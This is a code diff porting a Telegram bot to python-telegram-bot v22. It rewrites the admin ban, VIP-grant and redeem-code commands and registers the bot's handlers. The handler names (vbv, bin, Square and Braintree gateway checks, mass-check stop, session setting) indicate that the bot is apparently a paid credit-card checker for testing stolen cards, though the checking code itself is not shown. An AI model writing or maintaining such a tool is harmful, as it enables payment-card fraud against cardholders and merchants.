-        await bot.reply_to(message, premium_emoji(f"❌ Could not resolve user: {esc(err)}"))
-        return
+        await update.message.reply_text(premium_emoji(f"❌ Could not resolve: {esc(err)}"), parse_mode=ParseMode.HTML); return
     if not is_banned(target):
-        await bot.reply_to(message, premium_emoji("❌ This user is not banned."))
-        return
+        await update.message.reply_text(premium_emoji("❌ This user is not banned."), parse_mode=ParseMode.HTML); return
     remove_ban(target)
-    await bot.reply_to(message, premium_emoji(f"✅ User <code>{esc(target)}</code> unbanned."))
-    try:
-        await bot.send_message(target, premium_emoji("✅ You have been unbanned."))
-    except Exception:
-        pass
+    await update.message.reply_text(premium_emoji(f"✅ User <code>{esc(target)}</code> unbanned."), parse_mode=ParseMode.HTML)
+    try: await context.bot.send_message(target, premium_emoji("✅ You have been unbanned."), parse_mode=ParseMode.HTML)
+    except: pass
 
-@bot.message_handler(commands=['addprm'])
-async def add_prm(message):
-    if not _is_admin(message):
-        return
-    args = message.text.split()[1:]
+async def addprm_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not _is_admin(update.effective_user.id): return
+    args = context.args
     if len(args) < 2:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/addprm [id or @username] [days]</code>"))
-        return
-    target, err = await resolve_target_user(message, args[0])
+        await update.message.reply_text(premium_emoji("💡 Usage: <code>/addprm [id or @username] [days]</code>"), parse_mode=ParseMode.HTML); return
+    target, err = await resolve_target_user(args[0])
     if not target:
-        await bot.reply_to(message, premium_emoji(f"❌ Could not resolve user: {esc(err)}"))
-        return
+        await update.message.reply_text(premium_emoji(f"❌ Could not resolve: {esc(err)}"), parse_mode=ParseMode.HTML); return
     try:
         days = int(args[1])
-        if days <= 0:
-            raise ValueError
-    except Exception:
-        await bot.reply_to(message, premium_emoji("❌ Invalid number of days."))
-        return
-    VIP_USERS[target] = int(time.time()) + days * 86400
-    expiry_dt = datetime.fromtimestamp(VIP_USERS[target]).strftime("%Y-%m-%d %H:%M")
-    await bot.reply_to(message, premium_emoji(f"✅ VIP added for <code>{esc(target)}</code> for <code>{esc(days)}</code> days.\n📅 Expires: <code>{esc(expiry_dt)}</code>"))
+        if days <= 0: raise ValueError
+    except:
+        await update.message.reply_text(premium_emoji("❌ Invalid days."), parse_mode=ParseMode.HTML); return
+    exp_ts = int(time.time()) + days * 86400
+    VIP_USERS[target] = exp_ts
+    exp_dt = datetime.fromtimestamp(exp_ts).strftime("%Y-%m-%d %H:%M")
+    await update.message.reply_text(premium_emoji(f"✅ VIP added for <code>{esc(target)}</code> for <code>{esc(days)}</code> days.\n📅 Expires: <code>{esc(exp_dt)}</code>"), parse_mode=ParseMode.HTML)
 
-@bot.message_handler(commands=['rmprm'])
-async def remove_prm(message):
-    if not _is_admin(message):
-        return
-    args = message.text.split()[1:]
+async def rmprm_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not _is_admin(update.effective_user.id): return
+    args = context.args
     if not args:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/rmprm [id or @username]</code>"))
-        return
-    target, err = await resolve_target_user(message, args[0])
+        await update.message.reply_text(premium_emoji("💡 Usage: <code>/rmprm [id or @username]</code>"), parse_mode=ParseMode.HTML); return
+    target, err = await resolve_target_user(args[0])
     if not target:
-        await bot.reply_to(message, premium_emoji(f"❌ Could not resolve user: {esc(err)}"))
-        return
+        await update.message.reply_text(premium_emoji(f"❌ Could not resolve: {esc(err)}"), parse_mode=ParseMode.HTML); return
     VIP_USERS.pop(target, None)
-    await bot.reply_to(message, premium_emoji(f"✅ VIP removed for <code>{esc(target)}</code>. User is now free."))
+    await update.message.reply_text(premium_emoji(f"✅ VIP removed for <code>{esc(target)}</code>. Now free."), parse_mode=ParseMode.HTML)
 
-@bot.message_handler(commands=['wafa'])
-async def wafa_command(message):
-    if not _is_admin(message):
-        return
-    args = message.text.split()[1:]
+async def wafa_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not _is_admin(update.effective_user.id): return
+    args = context.args
     if len(args) < 2:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/wafa [days] [max_users]</code>"))
-        return
+        await update.message.reply_text(premium_emoji("💡 Usage: <code>/wafa [days] [max_users]</code>"), parse_mode=ParseMode.HTML); return
     try:
         duration, max_users = int(args[0]), int(args[1])
         code = "WAFA-" + "-".join("".join(random.choices(string.ascii_uppercase + string.digits, k=4)) for _ in range(3))
         CODES[code] = {"duration": duration, "max_users": max_users, "used": 0, "created": time.time()}
-        await bot.reply_to(message, premium_emoji(f"💰 Code: <code>{esc(code)}</code>\n⏱ Duration: <code>{esc(duration)}</code> days\n👥 Max users: <code>{esc(max_users)}</code>"))
-    except Exception:
-        await bot.reply_to(message, premium_emoji("❌ Invalid arguments."))
+        await update.message.reply_text(premium_emoji(f"💰 Code: <code>{esc(code)}</code>\n⏱ Duration: <code>{esc(duration)}</code> days\n👥 Max users: <code>{esc(max_users)}</code>"), parse_mode=ParseMode.HTML)
+    except:
+        await update.message.reply_text(premium_emoji("❌ Invalid arguments."), parse_mode=ParseMode.HTML)
 
-@bot.message_handler(commands=['code'])
-async def code_command(message):
-    if await banned_guard(message):
-        return
-    args = message.text.split()[1:]
+async def code_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if await check_ban(update): return
+    args = context.args
     if not args:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/code [key]</code>"))
-        return
+        await update.message.reply_text(premium_emoji("💡 Usage: <code>/code [key]</code>"), parse_mode=ParseMode.HTML); return
     code = args[0].upper()
     if code not in CODES:
-        await bot.reply_to(message, premium_emoji("❌ Invalid code."))
-        return
+        await update.message.reply_text(premium_emoji("❌ Invalid code."), parse_mode=ParseMode.HTML); return
     cd = CODES[code]
     if cd["used"] >= cd["max_users"]:
-        await bot.reply_to(message, premium_emoji("❌ This code has reached its maximum uses."))
-        return
-    uid = message.from_user.id
+        await update.message.reply_text(premium_emoji("❌ Max uses reached."), parse_mode=ParseMode.HTML); return
+    uid = update.effective_user.id
     if uid in VIP_USERS and VIP_USERS[uid] > time.time():
-        await bot.reply_to(message, premium_emoji("❌ You already have an active VIP subscription."))
-        return
+        await update.message.reply_text(premium_emoji("❌ Already active VIP."), parse_mode=ParseMode.HTML); return
     duration = cd["duration"]
-    expiry_ts = int(time.time()) + duration * 86400
-    VIP_USERS[uid] = expiry_ts
+    exp_ts = int(time.time()) + duration * 86400
+    VIP_USERS[uid] = exp_ts
     cd["used"] += 1
-    expiry_dt = datetime.fromtimestamp(expiry_ts).strftime("%Y-%m-%d %H:%M")
-    await bot.reply_to(message, premium_emoji(f"✅ تم الاسترد بنجاح\n📅 سينتهي يوم <code>{esc(expiry_dt)}</code>"))
+    exp_dt = datetime.fromtimestamp(exp_ts).strftime("%Y-%m-%d %H:%M")
+    text = f"✅ <b>VIP Activated</b>\n⏱ Duration: <code>{esc(duration)}</code> days\n📅 Expires: <code>{esc(exp_dt)}</code>\n💎 Status: Premium"
+    await update.message.reply_text(premium_emoji(text), parse_mode=ParseMode.HTML)
 
-# ==================== Cleanup ====================
+# ==================== CLEANUP & MAIN ====================
 async def cleanup_task():
     while True:
         await asyncio.sleep(300)
         now = time.time()
         for uid, e in list(pending_files.items()):
             if now - e.get("ts", 0) > 1800:
-                try:
-                    os.remove(e["file_path"])
-                except Exception:
-                    pass
+                try: os.remove(e["file_path"])
+                except: pass
                 pending_files.pop(uid, None)
         for k, e in list(FL_STORAGE.items()):
             try:
                 ts = int(k.split("_")[1])
                 if now - ts > 3600:
-                    try:
-                        os.remove(e["fp"])
-                    except Exception:
-                        pass
+                    try: os.remove(e["fp"])
+                    except: pass
                     FL_STORAGE.pop(k, None)
-            except Exception:
-                pass
+            except: pass
 
-# ==================== Main ====================
 async def main():
     await init_telethon()
     asyncio.create_task(cleanup_task())
-    print("🚀 Bot Started!")
-    await bot.infinity_polling()
+    app = Application.builder().token(TOKEN).build()
+
+    # Commands
+    app.add_handler(CommandHandler("start", start_cmd))
+    app.add_handler(CommandHandler("vbv", vbv_cmd))
+    app.add_handler(CommandHandler("sq", sq_cmd))
+    app.add_handler(CommandHandler("stop", stop_cmd))
+    app.add_handler(CommandHandler("clean", clean_cmd))
+    app.add_handler(CommandHandler("split", split_cmd))
+    app.add_handler(CommandHandler("bin", bin_cmd))
+    app.add_handler(CommandHandler("fl", fl_cmd))
+    app.add_handler(CommandHandler("scr", scr_cmd))
+    app.add_handler(CommandHandler("set_session", set_session_cmd))
+    app.add_handler(CommandHandler("set_square", set_square_cmd))
+    app.add_handler(CommandHandler("show_square", show_square_cmd))
+    app.add_handler(CommandHandler("ban_user", ban_user_cmd))
+    app.add_handler(CommandHandler("unban_user", unban_user_cmd))
+    app.add_handler(CommandHandler("addprm", addprm_cmd))
+    app.add_handler(CommandHandler("rmprm", rmprm_cmd))
+    app.add_handler(CommandHandler("wafa", wafa_cmd))
+    app.add_handler(CommandHandler("code", code_cmd))
+    app.add_handler(MessageHandler(filters.Document.ALL, handle_file))
+
+    # Callbacks
+    app.add_handler(CallbackQueryHandler(auth_panel, pattern="^auth_panel$"))
+    app.add_handler(CallbackQueryHandler(braintree_info_cb, pattern="^braintree_info$"))
+    app.add_handler(CallbackQueryHandler(tools_panel, pattern="^tools_panel$"))
+    app.add_handler(CallbackQueryHandler(my_account_cb, pattern="^my_account$"))
+    app.add_handler(CallbackQueryHandler(back_start_cb, pattern="^back_start$"))
+    app.add_handler(CallbackQueryHandler(vip_cmds_cb, pattern="^vip_cmds$"))
+    app.add_handler(CallbackQueryHandler(check_panel, pattern="^check_panel$"))
+    app.add_handler(CallbackQueryHandler(check_square_cb, pattern="^check_square$"))
+    app.add_handler(CallbackQueryHandler(stop_mass_callback, pattern="^stop_mass_"))
+    app.add_handler(CallbackQueryHandler(gateway_callback, pattern="^gateway_"))
+    app.add_handler(CallbackQueryHandler(fl_pick_callback, pattern="^fl_pick_"))
+
+    print("🚀 Bot Started (PTB v22)!")
+    await app.run_polling()
 
 if __name__ == "__main__":
     asyncio.run(main())
